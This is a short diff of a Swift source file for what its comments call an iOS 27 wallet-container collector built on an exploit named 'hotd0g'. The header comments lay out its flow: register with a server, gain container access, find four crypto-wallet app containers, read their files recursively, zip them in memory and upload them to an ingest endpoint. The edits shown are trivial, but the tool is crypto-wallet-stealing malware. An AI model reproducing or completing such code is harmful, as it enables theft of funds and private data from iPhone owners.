@@ -1,4 +1,4 @@
-// XYH27 —— 基于 hotd0g（lostfnm）的 iOS 27 钱包容器采集端
+﻿// XYH27 —— 基于 hotd0g（lostfnm）的 iOS 27 钱包容器采集端
 // 流程：心跳注册 → hd_connect / hd_photos_grant(containers) → 读 metadata 找 4 个钱包容器
 //       → 递归读文件 → 内存 zip → 上传 /api/ingest/upload (kind=wallet_zip)
 // 注意：hotd0g 只能读 Containers / Media / Library，读不到 Keychain。
@@ -207,7 +207,7 @@ enum HZFlow {
         }
     }
 
-    static func run(cfg: HZConfig, log: (String) -> Void) {
+    static func run(cfg: HZConfig, log: @escaping (String) -> Void) {
         log("hotd0g 采集端启动 uuid=\(cfg.uuid.prefix(8))… base=\(cfg.base)")
 
         // 1) 心跳注册
@@ -625,3 +625,4 @@ struct HZWebPanel: UIViewRepresentable {
         }
     }
 }
+
